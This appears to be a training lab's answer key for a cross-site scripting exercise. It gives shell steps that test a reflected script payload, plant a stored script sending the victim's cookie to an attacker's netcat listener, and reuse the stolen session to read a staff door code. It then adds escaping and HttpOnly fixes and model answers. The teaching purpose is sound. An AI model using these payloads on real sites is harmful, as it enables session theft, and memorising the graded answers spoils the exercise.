@@ -1,0 +1,102 @@
+# Answer key for xss.
+- - on: attacker
+    run: |
+      curl -s "http://10.0.0.10:{{port}}/index.php" | grep -oE '<b>[A-Za-z]+:</b>' | head -1 | sed -E 's/<b>([A-Za-z]+):<\/b>/\1/' > /home/student/welcome-author.txt
+- - on: attacker
+    run: |
+      curl -s -G "http://10.0.0.10:{{port}}/search.php" --data-urlencode 'q=<script>alert(document.cookie)</script>' | grep 'You searched for:' > /home/student/reflected-line.txt
+      cat /home/student/reflected-line.txt
+- - on: attacker
+    run: |
+      setsid nc -lk -p {{lport}} >> /home/student/capture.log 2>/dev/null </dev/null &
+      sleep 1
+      curl -s --data-urlencode 'author=you' \
+        --data-urlencode "body=<script>new Image().src='http://10.0.0.20:{{lport}}/note?c='+document.cookie</script>" \
+        "http://10.0.0.10:{{port}}/index.php" >/dev/null
+      sleep 1
+  - on: victim
+    run: |
+      # There is no real browser here, so we imitate exactly what one would do when it loads
+      # the board and runs the stored script: load the page with victim's cookie (to show the
+      # script really is served to a visitor), then send the request the script's
+      # new Image().src would have sent, carrying victim's own cookie to the attacker's listener.
+      curl -s -b /tmp/.browser/cookies "http://10.0.0.10:{{port}}/index.php" >/dev/null
+      cookie=$(awk -F'\t' '/\tsid\t/{print $7}' /tmp/.browser/cookies)
+      curl -s -m 3 "http://10.0.0.20:{{lport}}/note?c=sid=$cookie" >/dev/null
+  - on: attacker
+    run: |
+      sleep 1
+      grep 'sid=' /home/student/capture.log | tail -1 | sed 's#.*sid=##; s#[& ].*##' > /home/student/stolen-cookie.txt
+      cat /home/student/stolen-cookie.txt
+- - on: attacker
+    run: |
+      cookie=$(cat /home/student/stolen-cookie.txt | tr -d ' \t\r\n')
+      curl -s -b "sid=$cookie" "http://10.0.0.10:{{port}}/staff.php" | sed -n "s/.*door code: \([^<]*\)<\/p>.*/\1/p" > /home/student/door-code.txt
+      cat /home/student/door-code.txt
+- - on: web
+    run: |
+      sudo tee /srv/app/search.php > /dev/null <<'EOT'
+      <?php
+      // Searches the messages for a word and says what was searched for.
+      $db = new PDO('sqlite:/srv/app/app.db');
+      $q = $_GET['q'] ?? '';
+      ?>
+      <html><body>
+      <h1>Search the board</h1>
+      <form method="get" action="search.php">
+      <input name="q"> <input type="submit" value="Search">
+      </form>
+      <?php
+      if ($q !== '') {
+          echo "<p>You searched for: " . htmlspecialchars($q) . "</p>\n";
+          $st = $db->prepare("select author, body from msgs where body like ?");
+          $st->execute(['%' . $q . '%']);
+          foreach ($st as $m) { echo "<p>" . htmlspecialchars($m['author']) . " wrote: " . htmlspecialchars($m['body']) . "</p>\n"; }
+      }
+      ?>
+      <p><a href="index.php">Back to the board</a></p>
+      </body></html>
+      EOT
+      sudo tee /srv/app/index.php > /dev/null <<'EOT'
+      <?php
+      // The staff board: shows every message and lets anyone add one.
+      $db = new PDO('sqlite:/srv/app/app.db');
+      if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+          // The message text itself is sent safely with a prepared statement.
+          $st = $db->prepare("insert into msgs(author, body) values(?, ?)");
+          $st->execute([$_POST['author'] ?? 'anon', $_POST['body'] ?? '']);
+      }
+      ?>
+      <html><body>
+      <h1>Staff board</h1>
+      <p><a href="search.php">Search the board</a> | <a href="login.php">Staff sign in</a></p>
+      <?php
+      foreach ($db->query("select author, body from msgs order by id") as $m) {
+          echo "<p><b>" . htmlspecialchars($m['author']) . ":</b> " . htmlspecialchars($m['body']) . "</p>\n";
+      }
+      ?>
+      <form method="post" action="index.php">
+      <p>Name: <input name="author"></p>
+      <p>Message: <input name="body" size="50"></p>
+      <p><input type="submit" value="Post"></p>
+      </form>
+      </body></html>
+      EOT
+      grep htmlspecialchars /srv/app/search.php /srv/app/index.php
+- - on: web
+    run: |
+      sudo tee /srv/app/login.php > /dev/null <<'EOT'
+      <?php
+      // Signs a staff member in and hands out the session cookie "sid".
+      if (($_POST['user'] ?? '') === '{{who}}' && ($_POST['pw'] ?? '') === '{{pw}}') {
+          setcookie('sid', '{{sid}}', ['path' => '/', 'httponly' => true]);
+          echo "<html><body><p>Signed in.</p><a href=\"staff.php\">Staff area</a></body></html>";
+      } else {
+          echo "<html><body><p>Wrong name or password.</p></body></html>";
+      }
+      EOT
+      grep setcookie /srv/app/login.php
+- - answers:
+      - victim (10.0.0.30), because its browser ran the script
+      - "It turns the special HTML characters < > & and quotes into harmless text such as &lt; and &gt;, so the browser displays them as literal characters instead of treating them as tags. A normal message has none of those characters, so there is nothing for htmlspecialchars to change, and it looks exactly the same as before."
+      - "HttpOnly does not stop the cookie from being sent to the real site over an insecure channel, and it does not stop an attacker who can see the raw network traffic (sniffing) or who tricks the browser into sending the cookie to the real server on their behalf (such as cross-site request forgery). Escaping output is still needed because a script can still change the page, trick the user, or act using other things it can read, even without the cookie."
